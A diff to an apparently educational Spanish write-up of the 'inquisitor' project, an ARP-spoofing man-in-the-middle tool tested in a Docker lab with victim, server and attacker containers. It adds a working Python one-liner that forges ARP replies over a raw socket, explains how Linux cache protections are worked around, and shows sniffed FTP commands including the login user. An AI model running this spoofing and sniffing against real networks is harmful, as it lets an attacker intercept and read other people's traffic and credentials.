@@ -24,7 +24,7 @@ Qué es fijo y qué varía:
 
 ## 0. El enunciado
 
-Un programa `inquisitor` para Linux que:
+**Qué pide.** Un programa `inquisitor` para Linux que:
 
 - recibe al menos 4 parámetros: `<IP-src> <MAC-src> <IP-target> <MAC-target>`;
 - solo acepta **IPv4**, no se cae nunca y gestiona todos los errores de entrada;
@@ -36,6 +36,15 @@ Un programa `inquisitor` para Linux que:
 
 Hay que trabajar en contenedor o VM (sockets en crudo), con un Makefile que
 levante todo, y preparar una batería de pruebas con FTP.
+
+**Qué tenemos.** Una máquina Linux con Docker, Python 3 y el enunciado. Nada
+más: ni servidor, ni cliente, ni red.
+
+**Qué no sabemos todavía.** Cómo se monta un laboratorio con tres máquinas;
+por qué una máquina de la misma red no ve lo que se dicen otras dos; cómo se
+consigue que lo vea; cómo se reenvía el tráfico para que nadie se entere; cómo
+se leen nombres de fichero dentro de las tramas; y cómo se deja todo como
+estaba al salir. Cada pregunta aparece cuando el paso anterior la provoca.
 
 ---
 
@@ -144,12 +153,125 @@ respuesta ARP falsa, "10.42.0.10 está en 02:42:0a:2a:00:30", debería
 actualizar su caché y empezar a mandarme a mí lo que va para el servidor.
 
 Eso solo da una dirección (víctima → servidor). Para ver también las
-respuestas hay que engañar al servidor igual: "10.42.0.20 está en
-02:42:0a:2a:00:30". Las dos mentiras a la vez son el **full duplex** del
-enunciado.
+respuestas habrá que engañar al servidor igual. Pero primero probamos una
+sola mentira, a mano.
 
-`inquisitor` construye esas dos respuestas a mano (trama Ethernet + mensaje
-ARP con `struct`, enviadas por un socket `AF_PACKET`):
+### Primer intento: una respuesta falsa enviada a mano
+
+Una respuesta ARP es una trama Ethernet (MAC destino, MAC origen, tipo
+`0x0806`) seguida del mensaje ARP: tipo de hardware, tipo de protocolo,
+tamaños, operación (2 = respuesta) y cuatro campos: MAC y IP de quien dice,
+MAC e IP de a quién se lo dice. La mentira es el campo "MAC de quien dice".
+La armamos con `struct` y la mandamos por un socket `AF_PACKET`, como el
+*sniffer* de la sección 2. Con el laboratorio recién levantado (`make re`,
+cachés vacías):
+
+```sh
+docker exec inquisitor_attacker python3 -c '
+import socket, struct
+mac = lambda s: bytes.fromhex(s.replace(":", ""))
+ip = socket.inet_aton
+yo, victima = mac("02:42:0a:2a:00:30"), mac("02:42:0a:2a:00:20")
+eth = victima + yo + struct.pack("!H", 0x0806)
+arp = struct.pack("!HHBBH", 1, 0x0800, 6, 4, 2) + yo + ip("10.42.0.10") + victima + ip("10.42.0.20")
+s = socket.socket(socket.AF_PACKET, socket.SOCK_RAW)
+s.bind(("eth0", 0))
+print(s.send(eth + arp), "bytes enviados")'
+```
+
+```
+42 bytes enviados
+$ docker exec inquisitor_victim ip neigh
+$
+```
+
+Se envía, pero la caché de la víctima sigue **vacía**: no ha pasado nada.
+
+### Por qué no basta
+
+Miramos cómo trata Linux las respuestas que nadie ha pedido:
+
+```
+$ docker exec inquisitor_victim cat /proc/sys/net/ipv4/conf/eth0/arp_accept
+0
+```
+
+Con `arp_accept=0` (el valor por defecto), una respuesta no pedida
+**actualiza** una entrada que ya existe, pero no **crea** una nueva. Así que
+primero hay que provocar que la entrada exista: un `ping` de la víctima al
+servidor. Y repetimos el envío justo después:
+
+```
+$ docker exec inquisitor_victim ping -c1 10.42.0.10 | head -3
+PING 10.42.0.10 (10.42.0.10) 56(84) bytes of data.
+64 bytes from 10.42.0.10: icmp_seq=1 ttl=64 time=0.101 ms
+
+$ docker exec inquisitor_victim ip neigh
+10.42.0.10 dev eth0 lladdr 02:42:0a:2a:00:10 REACHABLE
+# (repetimos el envío a mano, justo después del ping)
+42 bytes enviados
+$ docker exec inquisitor_victim ip neigh
+10.42.0.10 dev eth0 lladdr 02:42:0a:2a:00:10 REACHABLE
+```
+
+Ahora la entrada existe, pero **sigue con la MAC real**. Algo más la protege.
+Miramos el parámetro `locktime` de la interfaz:
+
+```
+$ docker exec inquisitor_victim cat /proc/sys/net/ipv4/neigh/eth0/locktime
+100
+```
+
+100 centésimas, es decir 1 s. Es coherente con lo que vemos: Linux no deja
+cambiar la MAC de una entrada recién actualizada. (No lo hemos aislado más
+allá de esto: sabemos que el envío inmediato falla y que, esperando, funciona.)
+Esperamos un par de segundos y repetimos el envío:
+
+```
+$ docker exec inquisitor_victim ip neigh
+10.42.0.10 dev eth0 lladdr 02:42:0a:2a:00:30 REACHABLE
+```
+
+Hipótesis confirmada: la víctima ya manda a la MAC del atacante lo que va al
+servidor. Dos lecciones: la entrada debe existir antes, y la mentira debe
+llegar un poco después de la última actualización.
+
+### Cuánto dura una mentira
+
+Nos preguntamos si una sola respuesta falsa basta. Con la entrada ya
+envenenada, y sin que la víctima haga nada, miramos la caché cada 10 s
+(salida recortada):
+
+```
+t=10s 10.42.0.10 dev eth0 lladdr 02:42:0a:2a:00:30 REACHABLE
+t=30s 10.42.0.10 dev eth0 lladdr 02:42:0a:2a:00:30 REACHABLE
+t=40s 10.42.0.10 dev eth0 lladdr 02:42:0a:2a:00:30 STALE
+...
+t=120s 10.42.0.10 dev eth0 lladdr 02:42:0a:2a:00:30 STALE
+```
+
+La mentira aguanta mientras nadie la usa. Pero en cuanto la víctima manda
+tráfico a esa IP (un `ping`), la entrada se revalida y se corrige sola en
+pocos segundos:
+
+```
+$ docker exec inquisitor_victim ping -c1 10.42.0.10
+t=0s+ 10.42.0.10 dev eth0 lladdr 02:42:0a:2a:00:30 DELAY
+t=3s+ 10.42.0.10 dev eth0 lladdr 02:42:0a:2a:00:30 DELAY
+t=4s+ 10.42.0.10 dev eth0 lladdr 02:42:0a:2a:00:10 STALE
+```
+
+(Precaución, no observado: no capturamos la trama que corrige la entrada; por
+el estado `DELAY` suponemos que es la comprobación ARP del propio kernel, a la
+que el servidor responde con su MAC real.) La conclusión es práctica: una
+mentira no basta, hay que **repetirla**. `inquisitor` la reenvía cada 2 s
+(`REPOISON_EVERY`), mucho antes de que el tráfico real la deshaga.
+
+### Los dos sentidos y el bucle
+
+Para ver también las respuestas hay que engañar al servidor igual:
+"10.42.0.20 está en 02:42:0a:2a:00:30". Es el mismo envío con los papeles
+cambiados. Las dos mentiras a la vez son el **full duplex** del enunciado:
 
 | A quién | Ethernet destino | "La IP ... | ... está en la MAC" |
 |---|---|---|---|
@@ -157,11 +279,26 @@ ARP con `struct`, enviadas por un socket `AF_PACKET`):
 | servidor | MAC servidor | 10.42.0.20 (víctima) | la mía |
 
 Los cuatro parámetros del enunciado son justo lo que hace falta: las IP para
-saber qué mentir, las MAC para saber a quién mandar cada mentira.
+saber qué mentir, las MAC para saber a quién mandar cada mentira. Esto, en
+bucle cada 2 s y precedido de un `ping` que crea las entradas, es el núcleo de
+`inquisitor`.
 
-### Comprobarlo
+### Comprobarlo con el programa
 
-Terminal 1 (las cachés ya tienen entradas por la sesión de la sección 2):
+Primero, con el laboratorio recién levantado y sin `ping`, 5 segundos de
+ataque:
+
+```
+$ docker exec inquisitor_attacker timeout -s INT 5 inquisitor 10.42.0.10 02:42:0a:2a:00:10 10.42.0.20 02:42:0a:2a:00:20 >/dev/null
+$ docker exec inquisitor_victim ip neigh
+$ docker exec inquisitor_server ip neigh
+$
+```
+
+Las dos cachés siguen vacías, como en el intento manual. Por eso `make attack`
+hace un `ping` de la víctima al servidor antes de lanzar el programa (lee las
+MAC de `/sys/class/net/eth0/address` y las pasa como parámetros; la primera
+línea que imprime es el comando que lanza). Terminal 1:
 
 ```
 $ make attack
@@ -170,10 +307,6 @@ inquisitor 1.0 on eth0 (02:42:0a:2a:00:30, 10.42.0.30)
   poisoning 10.42.0.10 (02:42:0a:2a:00:10) <-> 10.42.0.20 (02:42:0a:2a:00:20)
   watching FTP file names; Ctrl+C to stop and restore
 ```
-
-(`make attack` hace un `ping` de la víctima al servidor (ver más abajo por
-qué), lee las MAC de server y victim de `/sys/class/net/eth0/address` y llama
-a `inquisitor` en el atacante; la primera línea es el comando que lanza.)
 
 Terminal 2, unos segundos después:
 
@@ -184,46 +317,7 @@ $ docker exec inquisitor_server ip neigh
 10.42.0.20 dev eth0 lladdr 02:42:0a:2a:00:30 REACHABLE
 ```
 
-Las dos cachés apuntan a la MAC del atacante. Hipótesis confirmada.
-
-### Por qué hay que hacer algo de tráfico antes
-
-Con el laboratorio recién levantado (`make re`, cachés vacías), lanzar
-`inquisitor` directamente **no hace nada**: tras 5 segundos de ataque, la
-caché de la víctima sigue vacía.
-
-```
-$ docker exec inquisitor_attacker timeout -s INT 5 inquisitor 10.42.0.10 02:42:0a:2a:00:10 10.42.0.20 02:42:0a:2a:00:20 >/dev/null
-$ docker exec inquisitor_victim ip neigh
-$
-```
-
-Linux, con `arp_accept=0` (el valor por defecto), usa una
-respuesta ARP no pedida para **actualizar** una entrada que ya existe, pero no
-para **crear** una nueva:
-
-```
-$ docker exec inquisitor_victim cat /proc/sys/net/ipv4/conf/eth0/arp_accept
-0
-```
-
-Si entonces la víctima empieza a hablar con el servidor, aprende la MAC real
-y el veneno la sobrescribe en una de las siguientes rondas. Por eso la
-batería de pruebas y `make attack` hacen primero un `ping` entre víctima y
-servidor. A mano basta con:
-
-```sh
-docker exec inquisitor_victim ping -c1 10.42.0.10
-```
-
-(Crea las dos entradas: la de la víctima con la respuesta, la del servidor
-con la petición ARP de la víctima.)
-
-### Por qué repetir el veneno
-
-Las cachés no son permanentes: el tráfico legítimo y las propias peticiones
-ARP pueden devolver la entrada a la MAC real. `inquisitor` reenvía las dos
-respuestas falsas **cada 2 segundos** (`REPOISON_EVERY`).
+Las dos cachés apuntan a la MAC del atacante. Full duplex confirmado.
 
 ---
 
@@ -312,19 +406,79 @@ para dejar el laboratorio limpio.)
 
 ## 5. Ver los nombres de los ficheros
 
-Con el tráfico pasando por mí, falta encontrar en él los nombres.
+Con el tráfico pasando por mí, falta encontrar en él los nombres. ¿Dónde
+viajan? FTP usa dos conexiones: la de **control** (puerto 21), donde van los
+comandos en **texto plano** (`USER`, `PASS`, `RETR fichero`, `STOR fichero`...),
+y la de **datos** (puertos pasivos, aquí 21100-21110), donde va el contenido.
+Los nombres viajan en la de control, en claro: no hay nada que descifrar.
 
-FTP usa dos conexiones: la de **control** (puerto 21), donde van los comandos
-en **texto plano** (`USER`, `PASS`, `RETR fichero`, `STOR fichero`...), y la
-de **datos** (puertos pasivos, aquí 21100-21110), donde va el contenido. Los
-nombres viajan en la de control, en claro: no hay nada que descifrar.
+### Primer intento: el sniffer de la sección 2, imprimiendo el payload
 
-Con `make attack` corriendo en la terminal 1, en la terminal 2:
+Ya contábamos tramas al puerto 21; ahora imprimimos lo que llevan. Suponemos
+cabeceras de tamaño fijo (Ethernet 14 + IP 20 + TCP 20 = 54 bytes) y
+mostramos `f[54:]` de lo que va hacia el puerto 21. Con el ataque en marcha
+(`make attack` en otra terminal) lanzamos ese *sniffer* y, en una tercera,
+`make victim`. Salida recortada:
 
-```sh
-make victim
+```
+b'\x02\x04\x05\xb4\x04\x02\x08\nr\x1f\xe8\xcf\x00\x00\x00\x00\x01\x03\x03\n'
+b'\x02\x04\x05\xb4\x04\x02\x08\nr\x1f\xe8\xcf\x00\x00\x00\x00\x01\x03\x03\n'
+b'\x01\x01\x08\nr\x1f\xe8\xd0\xfd\x9c\xfa\x83USER ftpuser\r\n'
+b'\x01\x01\x08\nr\x1f\xe8\xd0\xfd\x9c\xfa\x83USER ftpuser\r\n'
+b'\x01\x01\x08\nr\x1f\xe8\xe8\xfd\x9c\xfa\x9aRETR report.txt\r\n'
+b'\x01\x01\x08\nr\x1f\xe8\xe8\xfd\x9c\xfa\x9aRETR report.txt\r\n'
 ```
 
+Dos problemas, a la vista:
+
+1. **Basura delante de cada comando**: 12 bytes (`\x01\x01\x08\n...`) antes de
+   `USER`. Son opciones TCP (dos NOP y la marca de tiempo): la cabecera TCP
+   mide 32 bytes, no 20. El tamaño real está en el *data offset* (el nibble
+   alto del byte 12 de la cabecera TCP), así que lo leemos en vez de
+   suponerlo. Con la cabecera IP pasa lo mismo, su tamaño está en el IHL (el
+   nibble bajo del primer byte). (Precaución, no observado: en este
+   laboratorio nunca vimos opciones IP; se lee el IHL por la misma razón,
+   para no depender de que la cabecera mida siempre 20.)
+2. **Cada línea sale dos veces.**
+
+### Cada línea salía dos veces
+
+Repetimos con el *sniffer* ya leyendo IHL y *data offset*, y usando
+`recvfrom` para ver el tercer campo de la dirección (el tipo de paquete):
+
+```
+pkttype 0 b'RETR report.txt\r\n'
+pkttype 4 b'RETR report.txt\r\n'
+pkttype 0 b'STOR loot.txt\r\n'
+pkttype 4 b'STOR loot.txt\r\n'
+```
+
+Los comandos salen ya limpios, pero duplicados, y la diferencia es el tipo:
+0 es `PACKET_HOST` (la trama que entra, dirigida a mi MAC) y 4 es
+`PACKET_OUTGOING` (la copia que sale cuando el kernel la reenvía).
+`AF_PACKET` entrega las dos, y cada nombre se imprimiría repetido. Decisión:
+descartar las tramas con `PACKET_OUTGOING`.
+
+Verificación: con el programa, cada nombre sale una sola vez (ver abajo, y el
+test "no FTP line is reported twice" de `make test`).
+
+### Un comando partido en dos paquetes
+
+Otra pregunta: ¿qué pasa si un comando llega partido? Lo forzamos con un
+cliente que manda `RETR rep` y, medio segundo después, `ort.txt\r\n`, con
+`TCP_NODELAY` para que viajen en dos segmentos. `inquisitor` en marcha:
+
+```
+[ftp] download: report.txt
+```
+
+Sale entero y una sola vez, porque el payload se junta **por líneas** con un
+buffer por conexión. (Precaución: no hemos visto fallar una versión sin
+buffer; solo comprobamos que con él esta prueba pasa.)
+
+### Qué sale
+
+Con `make attack` corriendo en la terminal 1, en la terminal 2 `make victim`.
 En la terminal 1 aparece:
 
 ```
@@ -334,24 +488,10 @@ En la terminal 1 aparece:
 [ftp] upload: loot.txt
 ```
 
-Cómo se saca, a mano y sin libpcap ni scapy:
-
-- Un segundo socket `AF_PACKET` (`ETH_P_ALL`), como el de la sección 2,
-  recibe todas las tramas.
-- Se parsea: Ethernet → IPv4 (saltando el IHL, la cabecera IP no siempre mide
-  20 bytes) → TCP (saltando el *data offset*) → payload. Solo cuenta el tráfico
-  **entre las dos víctimas** y con el puerto 21 en algún extremo.
-- El payload se junta **por líneas** con un buffer por conexión: un comando
-  puede llegar partido en dos paquetes.
-- De cada comando del cliente se saca el nombre según el verbo: `RETR` →
-  download, `STOR` → upload, `DELE`, `RNFR`/`RNTO`, `MKD`, `CWD` → cd, `LIST`...
-
-### Cada línea salía dos veces
-
-Al reenviar, el atacante ve cada trama **dos veces**: cuando entra (dirigida a
-su MAC) y cuando la vuelve a sacar ya reenviada. `AF_PACKET` entrega las dos,
-y cada nombre se imprimía duplicado. La solución: descartar las tramas con
-`PACKET_OUTGOING` (el tercer campo de la dirección que devuelve `recvfrom`).
+El nombre se saca según el verbo del cliente: `RETR` es download, `STOR`
+upload, `CWD` cd, y así con `DELE`, `RNFR`/`RNTO`, `MKD`, `LIST`... Solo
+cuenta el tráfico **entre las dos víctimas** y con el puerto 21 en algún
+extremo.
 
 ### Bonus `-v`: todo el tráfico, login incluido
 
@@ -379,16 +519,27 @@ inquisitor 1.0 on eth0 (02:42:0a:2a:00:30, 10.42.0.30)
   --> TYPE I
   <-- 200 Switching to Binary mode.
   --> PASV
-  <-- 227 Entering Passive Mode (10,42,0,10,82,117).
+  <-- 227 Entering Passive Mode (10,42,0,10,82,118).
   --> RETR report.txt
 [ftp] download: report.txt
-...
+  <-- 150 Opening BINARY mode data connection for report.txt (61 bytes).
+  <-- 226 Transfer complete.
+  --> CWD /upload
+[ftp] cd: /upload
+  <-- 250 Directory successfully changed.
+  --> TYPE I
+  <-- 200 Switching to Binary mode.
+  --> PASV
+  <-- 227 Entering Passive Mode (10,42,0,10,82,117).
   --> STOR loot.txt
 [ftp] upload: loot.txt
   <-- 150 Ok to send data.
   <-- 226 Transfer complete.
   --> QUIT
   <-- 221 Goodbye.
+
+inquisitor: restoring ARP tables...
+inquisitor: done.
 ```
 
 `-->` es una línea del cliente, `<--` una respuesta del servidor. La
@@ -478,17 +629,43 @@ su propio puerto del bridge.
 
 ### Que pare enseguida
 
-El bucle espera paquetes en un `select`. Tras una señal, Python **reanuda**
-el `select` solo (PEP 475) en vez de volver al bucle, así que con esperas de
-hasta 2 s el "done." tardaba hasta 3 s. Ahora cada espera dura como mucho
-0,2 s (`STOP_CHECK_EVERY`): de Ctrl+C a "done." pasa 1,4 s en la prueba, casi
-todo el segundo de las 5 rondas de restauración.
+Una pregunta: ¿cuánto tarda en salir tras Ctrl+C? Medimos en el contenedor
+desde que mandamos `SIGINT` hasta que el proceso termina (un script de unas
+líneas con `time.time()`), tres veces, en momentos distintos del ciclo de 2 s.
+Para reproducir el comportamiento de antes usamos una copia temporal del
+programa con `STOP_CHECK_EVERY = 2.0` (esperar hasta la siguiente ronda de
+veneno), sin tocar el original:
+
+```
+/tmp/inq_slow SIGINT a los 3.1 s -> sale tras 1.95 s
+/tmp/inq_slow SIGINT a los 3.5 s -> sale tras 1.56 s
+/tmp/inq_slow SIGINT a los 3.9 s -> sale tras 1.15 s
+```
+
+Casi un segundo de ese tiempo son las 5 rondas de restauración (5 x 0,2 s);
+el resto es espera inútil, hasta 2 s. La causa: el bucle espera paquetes en un
+`select`, y tras una señal Python **reanuda** el `select` solo (PEP 475) en
+vez de volver al bucle, así que no se entera hasta que termina la espera.
+Decisión: esperas cortas, de 0,2 s como mucho (`STOP_CHECK_EVERY`). Con el
+programa real:
+
+```
+inquisitor SIGINT a los 3.1 s -> sale tras 1.16 s
+inquisitor SIGINT a los 3.5 s -> sale tras 1.16 s
+inquisitor SIGINT a los 3.9 s -> sale tras 1.14 s
+```
+
+Ahora el tiempo es casi constante: el segundo de la restauración más una
+fracción. (Con la versión lenta el peor caso es 2 s de espera más 1 s de
+restauración, es decir los "hasta 3 s" que comprueba el test.)
 
 ---
 
 ## 7. Errores de entrada
 
-El enunciado pide que no se caiga nunca. Todo se valida antes de tocar la red:
+El enunciado pide que no se caiga nunca. ¿Qué pasa si le pasamos una IPv6,
+una MAC absurda o nuestra propia dirección? Probamos, y cada caso que falla
+motiva una comprobación antes de tocar la red:
 
 ```
 $ docker exec inquisitor_attacker inquisitor 999.1.2.3 02:42:0a:2a:00:10 10.42.0.20 02:42:0a:2a:00:20
@@ -527,7 +704,20 @@ Todos salen con código 1, salvo los de `argparse` (falta un argumento: 2) y
 
 ---
 
-## Cómo se ha comprobado (`make test`)
+## Epílogo
+
+### El programa por partes
+
+| Parte | Qué hace | Nació en la sección |
+|---|---|---|
+| Argumentos y validación | IPv4, MAC, interfaz, root | 7 |
+| Constructor de tramas ARP | las mentiras y la restauración | 3, 6 |
+| Bucle de envenenamiento | repite la mentira cada 2 s | 3 |
+| Sniffer FTP | lee tramas, reensambla líneas, saca nombres | 5 |
+| Comprobación de `sysctl` | avisa si el reenvío o los redirects están mal | 4 |
+| Parada limpia | `SIGINT`, esperas cortas, restauración | 6 |
+
+### Cómo se ha comprobado (`make test`)
 
 `tools/test.sh` se ejecuta en el **host** y dirige los tres contenedores con
 `docker exec` (el ataque abarca los tres, no cabe en uno). Hace el `ping`
@@ -588,7 +778,7 @@ arreglaba sola) y daba 22/22 con la red rota.
 
 ---
 
-## Preguntas clave
+### Preguntas clave
 
 | Pregunta | Respuesta corta |
 |---|---|
@@ -606,7 +796,7 @@ arreglaba sola) y daba 22/22 con la red rota.
 
 ---
 
-## Para qué sirve en el mundo real
+### Para qué sirve en el mundo real
 
 **Caso de uso.** Un ataque **man-in-the-middle (MITM)** en una red local: te
 colocas entre dos máquinas y todo su tráfico pasa por ti. Demuestra por qué los
